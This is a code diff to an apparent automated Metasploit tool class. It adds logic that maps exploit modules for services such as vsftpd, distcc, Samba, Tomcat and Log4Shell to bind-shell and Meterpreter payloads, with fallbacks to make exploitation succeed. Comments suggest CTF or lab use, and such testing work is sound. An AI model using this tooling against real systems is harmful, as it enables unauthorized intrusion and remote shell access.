@@ -257,6 +257,101 @@ class MetasploitToolEnhanced(Tool):
             self.logger.debug(f"Could not determine local IP: {e}")
             return '127.0.0.1'
 
+    def _select_payload(self, module_path: str, requested_payload: str = "") -> str:
+        """
+        Select appropriate payload based on module type and target OS.
+        
+        The module path typically indicates the target:
+        - exploit/unix/... -> Unix payloads (cmd/unix/bind_perl, etc.)
+        - exploit/linux/... -> Linux payloads
+        - exploit/windows/... -> Windows payloads
+        - exploit/multi/... -> Try generic, fall back to platform-specific
+        """
+        module_lower = module_path.lower()
+        
+        # CVE-specific payload mappings for known exploits
+        # IMPORTANT: Prefer bind shells over reverse shells to avoid network routing issues
+        cve_payload_map = {
+            # IRC exploits
+            "unreal_ircd": "cmd/unix/bind_perl",
+            "irc": "cmd/unix/bind_perl",
+            # FTP exploits
+            "vsftpd_234": "cmd/unix/interact",
+            "proftpd": "cmd/unix/bind_perl",
+            # Misc Unix exploits
+            "distcc_exec": "cmd/unix/bind_perl",
+            "distcc": "cmd/unix/bind_perl",
+            # Samba exploits - use cmd/unix for better compatibility
+            "samba": "cmd/unix/bind_perl",
+            "is_known_pipename": "cmd/unix/bind_perl",
+            "usermap": "cmd/unix/bind_netcat",
+            # Database exploits - use bind shells
+            "postgres": "cmd/unix/bind_perl",
+            "mysql": "cmd/unix/bind_perl",
+            # Java exploits
+            "tomcat": "java/meterpreter/bind_tcp",
+            "java_rmi": "java/meterpreter/bind_tcp",
+            "jboss": "java/meterpreter/bind_tcp",
+            # Web exploits
+            "struts": "cmd/unix/bind_perl",
+            "apache_mod_cgi": "cmd/unix/bind_perl",
+            "shellshock": "cmd/unix/bind_perl",
+            "log4j": "cmd/unix/bind_perl",
+            "log4shell": "cmd/unix/bind_perl",
+            # PHP exploits
+            "php": "php/bind_perl",
+            # VNC exploits
+            "vnc": "cmd/unix/bind_perl",
+        }
+        
+        # Check for known CVE patterns first
+        for pattern, payload in cve_payload_map.items():
+            if pattern in module_lower:
+                self.logger.info(f"Selected CVE-specific payload {payload} for module pattern '{pattern}'")
+                return payload
+        
+        # OS-based payload selection
+        if "/unix/" in module_lower or "/bsd/" in module_lower:
+            payload = "cmd/unix/bind_perl"
+            self.logger.info(f"Selected Unix payload: {payload}")
+            return payload
+            
+        elif "/linux/" in module_lower:
+            # Use cmd/unix/bind_perl for better cross-architecture compatibility
+            # linux/x86/shell_bind_tcp fails on 64-bit systems
+            payload = "cmd/unix/bind_perl"
+            self.logger.info(f"Selected Linux payload: {payload}")
+            return payload
+            
+        elif "/windows/" in module_lower:
+            # Try x64 first for modern systems
+            payload = "windows/x64/shell_bind_tcp"
+            self.logger.info(f"Selected Windows payload: {payload}")
+            return payload
+            
+        elif "/multi/" in module_lower:
+            # Multi-platform - check for Java/Python indicators
+            if "java" in module_lower or "tomcat" in module_lower:
+                payload = "java/meterpreter/bind_tcp"
+            elif "python" in module_lower:
+                payload = "python/meterpreter/bind_tcp"
+            elif "php" in module_lower:
+                payload = "php/bind_perl"
+            else:
+                # Default to cmd/unix for multi - most common in CTF/lab environments
+                payload = "cmd/unix/bind_perl"
+            self.logger.info(f"Selected multi-platform payload: {payload}")
+            return payload
+        
+        # If nothing matched and a valid payload was requested, use it
+        if requested_payload and requested_payload not in ("", "generic/shell_bind_tcp"):
+            self.logger.info(f"Using requested payload: {requested_payload}")
+            return requested_payload
+        
+        # Last resort - try cmd/unix/bind_perl (works on most Unix systems)
+        self.logger.warning(f"Could not determine payload for {module_path}, defaulting to cmd/unix/bind_perl")
+        return "cmd/unix/bind_perl"
+
     def execute(self, **kwargs) -> ToolResult:
         """
         Execute Metasploit exploit with enhanced output capture
@@ -315,7 +410,10 @@ class MetasploitToolEnhanced(Tool):
             module_path = params['module']
             target = params['target']
             port = params['port']
-            payload = params.get('payload', 'generic/shell_bind_tcp')
+            
+            # Use intelligent payload selection based on module type
+            requested_payload = params.get('payload', 'generic/shell_bind_tcp')
+            payload = self._select_payload(module_path, requested_payload)
             
             # Load exploit module
             try:
@@ -352,12 +450,30 @@ class MetasploitToolEnhanced(Tool):
             
             # Set payload only if module supports it
             payload_supported = 'PAYLOAD' in module_options
+            payload_set_successfully = False
+            
             if payload_supported:
-                try:
-                    exploit['PAYLOAD'] = payload
-                    self.logger.info(f"Set PAYLOAD to {payload}")
-                except Exception as payload_error:
-                    self.logger.warning(f"Could not set PAYLOAD option: {payload_error}")
+                # Try primary payload first, then fallbacks
+                payload_fallbacks = [
+                    payload,  # Primary selection
+                    "cmd/unix/bind_perl",  # Universal Unix fallback
+                    "cmd/unix/interact",   # Simple interaction
+                    "generic/shell_bind_tcp",  # Generic fallback
+                ]
+                
+                for try_payload in payload_fallbacks:
+                    try:
+                        exploit['PAYLOAD'] = try_payload
+                        self.logger.info(f"Set PAYLOAD to {try_payload}")
+                        payload = try_payload  # Update to actually used payload
+                        payload_set_successfully = True
+                        break
+                    except Exception as payload_error:
+                        self.logger.warning(f"Payload {try_payload} not compatible: {payload_error}")
+                        continue
+                
+                if not payload_set_successfully:
+                    self.logger.warning("No compatible payload found, proceeding without explicit payload")
                     payload_supported = False
             else:
                 self.logger.info(f"Module {module_path} does not support PAYLOAD option - using native payload delivery")
